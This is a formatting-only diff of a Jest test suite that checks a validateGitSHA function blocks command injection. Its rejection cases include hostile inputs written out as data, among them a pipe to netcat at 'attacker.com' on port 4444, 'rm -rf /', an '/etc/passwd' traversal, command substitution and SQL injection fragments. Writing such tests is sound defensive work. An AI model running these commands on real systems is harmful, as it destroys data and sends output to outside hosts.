@@ -54,13 +54,13 @@ describe('Fix 1b: Command Injection Prevention', () => {
 
     it('should accept various valid short SHAs (7-12)', () => {
       const validShortSHAs = [
-        'a1b2c3d',        // 7 chars
-        'a1b2c3d4',       // 8 chars
-        'a1b2c3d4e5',     // 10 chars
-        'a1b2c3d4e5f6',   // 12 chars
+        'a1b2c3d', // 7 chars
+        'a1b2c3d4', // 8 chars
+        'a1b2c3d4e5', // 10 chars
+        'a1b2c3d4e5f6', // 12 chars
       ];
 
-      validShortSHAs.forEach(sha => {
+      validShortSHAs.forEach((sha) => {
         expect(validateGitSHA(sha)).toBe(true);
       });
     });
@@ -90,15 +90,9 @@ describe('Fix 1b: Command Injection Prevention', () => {
     });
 
     it('should reject shell metacharacters', () => {
-      const injections = [
-        'abc123;ls',
-        'abc123|cat',
-        'abc123&rm',
-        'abc123>file',
-        'abc123<input',
-      ];
+      const injections = ['abc123;ls', 'abc123|cat', 'abc123&rm', 'abc123>file', 'abc123<input'];
 
-      injections.forEach(inj => {
+      injections.forEach((inj) => {
         expect(validateGitSHA(inj)).toBe(false);
       });
     });
@@ -114,61 +108,46 @@ describe('Fix 1b: Command Injection Prevention', () => {
     });
 
     it('should reject paths and directory traversal', () => {
-      const injections = [
-        '../../../etc/passwd',
-        './malicious.sh',
-        '/bin/bash',
-        '../../secrets',
-      ];
+      const injections = ['../../../etc/passwd', './malicious.sh', '/bin/bash', '../../secrets'];
 
-      injections.forEach(inj => {
+      injections.forEach((inj) => {
         expect(validateGitSHA(inj)).toBe(false);
       });
     });
 
     it('should reject pipes and redirection', () => {
-      const injections = [
-        'abc1234 | nc attacker.com 4444',
-        'abc1234 > /tmp/exfiltrate',
-        'abc1234 >> /tmp/log',
-      ];
+      const injections = ['abc1234 | nc attacker.com 4444', 'abc1234 > /tmp/exfiltrate', 'abc1234 >> /tmp/log'];
 
-      injections.forEach(inj => {
+      injections.forEach((inj) => {
         expect(validateGitSHA(inj)).toBe(false);
       });
     });
 
     it('should reject logical operators', () => {
-      const injections = [
-        'abc1234 && rm -rf /',
-        'abc1234 || malicious',
-        'abc1234 ; evil.sh',
-      ];
+      const injections = ['abc1234 && rm -rf /', 'abc1234 || malicious', 'abc1234 ; evil.sh'];
 
-      injections.forEach(inj => {
+      injections.forEach((inj) => {
         expect(validateGitSHA(inj)).toBe(false);
       });
     });
 
     it('should reject environment variable expansion', () => {
       const injections = [
+        // eslint-disable-next-line no-template-curly-in-string -- Shell syntax is intentional test input.
         'abc1234${HOME}',
         'abc1234$PATH',
         'abc1234$(echo pwned)',
       ];
 
-      injections.forEach(inj => {
+      injections.forEach((inj) => {
         expect(validateGitSHA(inj)).toBe(false);
       });
     });
 
     it('should reject SQL injection patterns', () => {
-      const injections = [
-        "abc1234'; DROP TABLE--",
-        "abc1234\" OR 1=1--",
-      ];
+      const injections = ["abc1234'; DROP TABLE--", 'abc1234" OR 1=1--'];
 
-      injections.forEach(inj => {
+      injections.forEach((inj) => {
         expect(validateGitSHA(inj)).toBe(false);
       });
     });
@@ -180,7 +159,7 @@ describe('Fix 1b: Command Injection Prevention', () => {
         'abc1234\u0041', // Unicode 'A'
       ];
 
-      injections.forEach(inj => {
+      injections.forEach((inj) => {
         expect(validateGitSHA(inj)).toBe(false);
       });
     });
@@ -198,16 +177,9 @@ describe('Fix 1b: Command Injection Prevention', () => {
     });
 
     it('should reject SHAs that are too short (< 7 chars)', () => {
-      const tooShort = [
-        'a',
-        'ab',
-        'abc',
-        'abcd',
-        'abcde',
-        'abcdef',
-      ];
+      const tooShort = ['a', 'ab', 'abc', 'abcd', 'abcde', 'abcdef'];
 
-      tooShort.forEach(sha => {
+      tooShort.forEach((sha) => {
         expect(validateGitSHA(sha)).toBe(false);
       });
     });
@@ -224,7 +196,7 @@ describe('Fix 1b: Command Injection Prevention', () => {
         'GHI1234567890def1234567890abcdef12345678', // G, H, I invalid
       ];
 
-      invalidChars.forEach(sha => {
+      invalidChars.forEach((sha) => {
         expect(validateGitSHA(sha)).toBe(false);
       });
     });
@@ -308,8 +280,8 @@ describe('Fix 1b: Command Injection Prevention', () => {
       // Simulate getting SHA from git
       const getSHAFromGit = (refname: string): string | null => {
         const gitRefs: Record<string, string> = {
-          'HEAD': 'abc1234567890def1234567890abcdef12345678',
-          'main': 'def4567890abcdef1234567890abcdef12345678',
+          HEAD: 'abc1234567890def1234567890abcdef12345678',
+          main: 'def4567890abcdef1234567890abcdef12345678',
           'hotfix/issue-123': 'ghi7890abcdef1234567890abcdef1234567890', // Invalid - contains 'g', 'h', 'i'
         };
 
@@ -329,7 +301,7 @@ describe('Fix 1b: Command Injection Prevention', () => {
         '`whoami > /tmp/pwned`',
       ];
 
-      untrustedSources.forEach(source => {
+      untrustedSources.forEach((source) => {
         expect(validateGitSHA(source)).toBe(false);
       });
     });
@@ -341,7 +313,7 @@ describe('Fix 1b: Command Injection Prevention', () => {
         'a1b2c3d4e5f6', // 12 chars
       ];
 
-      commonShortSHAs.forEach(sha => {
+      commonShortSHAs.forEach((sha) => {
         expect(validateGitSHA(sha)).toBe(true);
       });
     });
